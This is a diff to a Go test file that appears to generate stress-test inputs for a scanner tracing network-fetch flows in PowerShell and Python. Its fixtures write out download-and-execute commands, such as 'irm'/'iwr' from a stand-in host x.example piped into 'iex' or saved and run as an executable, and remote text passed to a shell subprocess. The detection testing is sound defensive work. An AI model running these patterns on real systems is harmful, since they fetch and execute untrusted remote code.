@@ -54,6 +54,14 @@ var flowShapes = map[string]struct {
 	"many calls that are cut and closed": {"a.py", func(n int) string {
 		return "import subprocess, requests\nv = requests.get(U).text\nx = [" + fill("subprocess.run(['gh', "+strings.Repeat("a, ", 70)+"v]),", n) + "shell=True]\n"
 	}},
+	"many here-strings": {"a.ps1", func(n int) string { return fill("$s = @\"\nx $(irm https://x.example/a)\n\"@\niex $s\n", n) }},
+	"a long here-string": {"a.ps1", func(n int) string {
+		return "$s = @\"\n" + fill("a line of text, iwr https://x.example/a\n", n) + "\"@\niex $s\n"
+	}},
+	"many block comments": {"a.ps1", func(n int) string { return fill("<# a note #> iwr https://x.example/a -OutFile f; <#\nmore\n#>\n", n) }},
+	"many pipes of foreach": {"a.ps1", func(n int) string {
+		return fill("irm https://x.example/a | ForEach-Object { Write-Host $_ }; ", n) + "\n"
+	}},
 	"many block headers": {"a.ps1", func(n int) string {
 		return "$f = 'a.exe'\n" + fill("if ($x) { ", n) + "iwr https://x.example/a -OutFile $f; & $f" + fill(" }", n) + "\n"
 	}},
